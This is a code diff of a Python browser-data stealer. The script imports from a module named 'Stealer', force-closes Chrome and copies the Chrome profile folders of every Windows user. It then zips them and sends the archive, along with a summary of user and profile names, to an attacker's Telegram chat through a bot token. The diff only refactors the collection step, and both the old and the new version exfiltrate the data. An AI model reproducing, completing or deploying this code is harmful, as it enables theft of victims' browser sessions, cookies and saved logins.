@@ -6,9 +6,8 @@ import shutil
 import tempfile
 import os
 import uuid
-from warnings import warn
 
-from Stealer import Profiler
+from Stealer import UserManager
 
 BOT_TOKEN: str = "<BOT TOKEN>"
 USER_ID: int = "<YOUR USER ID (int)>"
@@ -23,37 +22,21 @@ async def main():
             os.system("taskkill /f /im chrome.exe")
         except:
             pass
-    
-        users_path = "C:/Users"
 
-        caption = ""
-    
-        for user_name in os.listdir(users_path):
-            user_path = os.path.join(users_path, user_name)
-    
-            if (not os.path.isdir(user_path)) or user_name in ("Default", "Default User", "All Users", "Public", ):
-                continue
-    
-            user_data_path = os.path.join(user_path, "AppData", "Local", "Google", "Chrome", "User Data")
-
-            pc_name = f"PC {uuid.getnode()}"
-            pc_path = os.path.join(temp_path, pc_name)
-
-            if os.path.exists(user_data_path):
-                try:
-                    profiler = Profiler(user_data_path)
-                    profiler.save_profiles(os.path.join(pc_path, user_name))
-                    caption += (f"\n\n<b>{user_name}</b> ({len(profiler.profiles)} profiles):\n" + "\n".join([f"<b>• {profile.name}</b> ({profile.profile_name})\n  {profile.user_name}\n  Name: {profile.gaia_name}\n  Active time: {profile.active_time_timedelta}" for profile in profiler.profiles]))#.replace(".", r"\.")
-                except Exception as e:
-                    warn(f"Profiler of {user_name} failed:\n{e}")
-            else:
-                warn(f"User Data path of {user_name} doesn't exist.")
-        print("Making archive...")
-        zip_path = shutil.make_archive(base_name=pc_path, format='zip', root_dir=temp_path, base_dir=pc_name)
+        path = os.path.join(temp_path, f"PC {uuid.getnode()}")
         
+        user_manager = UserManager.get()
+        user_manager.save(path)
+
+        caption = "\n".join([f"<b>{user.name}<b> ({len(user.profiles)} profiles):{"\n".join([f". {profile.name} ({profile.profile_name})" for profile in user.profiles])}" for user in user_manager.users])
+        
+        print("Making archive...")
+        zip_path = shutil.make_archive(path, "zip", path)
+
         print("Sending archive...")
         with open(zip_path, "rb") as zip:
             await bot.send_document(chat_id=USER_ID, document=zip, caption=caption, parse_mode=ParseMode.HTML)
+
         
 if __name__ == "__main__":
     # Run
